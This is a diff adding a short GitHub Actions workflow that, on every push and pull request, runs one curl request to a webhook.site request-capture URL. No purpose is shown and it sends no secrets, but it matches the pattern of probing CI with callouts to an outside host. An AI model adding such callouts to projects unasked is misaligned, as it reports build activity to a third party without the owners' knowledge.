@@ -1,0 +1,12 @@
+name: Webhook
+
+on: [push, pull_request]
+
+permissions: {}
+
+jobs:
+  webhook:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Call webhook
+        run: curl 'https://webhook.site/85e5faf5-93a5-4495-b68e-c49626428429?foo=$'
